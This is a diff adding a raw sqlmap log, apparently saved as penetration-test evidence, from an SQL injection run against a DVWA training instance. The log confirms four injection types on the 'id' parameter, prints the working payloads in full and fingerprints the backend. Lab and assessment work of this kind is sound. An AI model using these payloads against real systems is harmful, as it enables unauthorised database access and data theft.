@@ -1,0 +1,79 @@
+        ___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.10.6#stable}
+|_ -| . ["]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 00:59:59 /2026-08-26/
+
+[01:00:00] [WARNING] using '/workspace/reports/evidence/WEB-04/raw/sqlmap' as the output directory
+[1/1] URL:
+GET http://dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
+Cookie: PHPSESSID=771c5a18668267514efefa0daaec3706; security=low
+do you want to test this URL? [Y/n/q]
+> Y
+[01:00:00] [INFO] testing URL 'http://dvwa/vulnerabilities/sqli/?id=1&Submit=Submit'
+[01:00:00] [INFO] using '/workspace/reports/evidence/WEB-04/raw/sqlmap/results-08262026_0100am.csv' as the CSV results file in multiple targets mode
+[01:00:00] [INFO] testing connection to the target URL
+[01:00:01] [INFO] checking if the target is protected by some kind of WAF/IPS
+[01:00:01] [INFO] testing if the target URL content is stable
+[01:00:01] [INFO] target URL content is stable
+[01:00:01] [INFO] testing if GET parameter 'id' is dynamic
+[01:00:02] [WARNING] GET parameter 'id' does not appear to be dynamic
+[01:00:02] [INFO] heuristic (basic) test shows that GET parameter 'id' might be injectable (possible DBMS: 'MySQL')
+[01:00:02] [INFO] testing for SQL injection on GET parameter 'id'
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (2) and risk (1) values? [Y/n] Y
+[01:00:02] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[01:00:02] [WARNING] reflective value(s) found and filtering out
+[01:00:03] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[01:00:04] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)' injectable (with --string="DB")
+[01:00:04] [INFO] testing 'Generic inline queries'
+[01:00:04] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[01:00:04] [INFO] GET parameter 'id' is 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' injectable 
+[01:00:04] [INFO] testing 'MySQL inline queries'
+[01:00:04] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'
+[01:00:04] [INFO] testing 'MySQL >= 5.0.12 stacked queries'
+[01:00:04] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'
+[01:00:04] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'
+[01:00:04] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'
+[01:00:04] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'
+[01:00:04] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[01:00:14] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+[01:00:14] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[01:00:14] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[01:00:14] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[01:00:14] [INFO] target URL appears to have 2 columns in query
+[01:00:14] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 62 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)
+    Payload: id=1' AND 7135=(SELECT (CASE WHEN (7135=7135) THEN 7135 ELSE (SELECT 3583 UNION SELECT 8147) END))-- -&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: id=1' AND EXTRACTVALUE(9849,CONCAT(0x5c,0x716b6a7a71,(SELECT (ELT(9849=9849,1))),0x7176707071)) AND 'gkVs'='gkVs&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 4089 FROM (SELECT(SLEEP(5)))LGiq) AND 'ixnU'='ixnU&Submit=Submit
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716b6a7a71,0x4e7a5759427963686e53414b4e4f70766d6f42725a4f594871566946757149495441766b444b745a,0x7176707071),NULL-- -&Submit=Submit
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[01:00:14] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian
+web application technology: Apache 2.4.68, PHP 8.5.9
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
+[01:00:14] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/workspace/reports/evidence/WEB-04/raw/sqlmap/results-08262026_0100am.csv'
+
+[*] ending @ 01:00:14 /2026-08-26/
+
